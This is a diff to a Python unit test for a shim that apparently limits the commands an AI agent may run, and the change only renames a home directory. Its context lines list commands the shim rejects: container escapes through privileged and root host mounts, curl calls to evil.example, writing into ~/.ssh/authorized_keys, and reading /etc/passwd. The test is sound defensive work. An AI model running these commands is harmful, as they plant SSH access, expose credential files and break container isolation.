@@ -123,7 +123,7 @@ class ShimTest(unittest.TestCase):
     # -- What the agent actually sends ------------------------------------
 
     def test_every_command_the_reference_agent_sends_is_passed_through_exactly(self) -> None:
-        self.assert_runs(["df", "-B1", "--output=avail", "/home/albert/.hypellm"])
+        self.assert_runs(["df", "-B1", "--output=avail", "/home/ops/.hypellm"])
         self.assert_runs(
             ["nvidia-smi", "--query-gpu=index,memory.used,memory.total",
              "--format=csv,noheader,nounits"]
@@ -191,7 +191,7 @@ class ShimTest(unittest.TestCase):
             ["--security-opt", "seccomp=unconfined"],
             ["--user", "0"],
             ["-v", "/:/host"],
-            ["-v", "/home/albert/.ssh:/ssh"],
+            ["-v", "/home/ops/.ssh:/ssh"],
             ["-v", f"{self.data}:/data"],
             ["-v", f"{self.data}/containers/../bin:/x"],
             ["-v", f"{self.data}/containers/qwen/../..:/x"],
@@ -296,7 +296,7 @@ class ShimTest(unittest.TestCase):
             ["nvidia-smi", "-pm", "1"],
             ["nvidia-smi", "--query-gpu=index", "--format=csv"],
             ["curl", "http://evil.example/x"],
-            ["curl", "-o", "/home/albert/.ssh/authorized_keys", "http://127.0.0.1:8000/"],
+            ["curl", "-o", "/home/ops/.ssh/authorized_keys", "http://127.0.0.1:8000/"],
             ["curl", "-K", "/etc/passwd", "http://127.0.0.1:8000/"],
             ["curl", "http://127.0.0.1:8000/", "http://127.0.0.1:8001/"],
             ["curl", "http://127.0.0.1.evil.example:80/"],
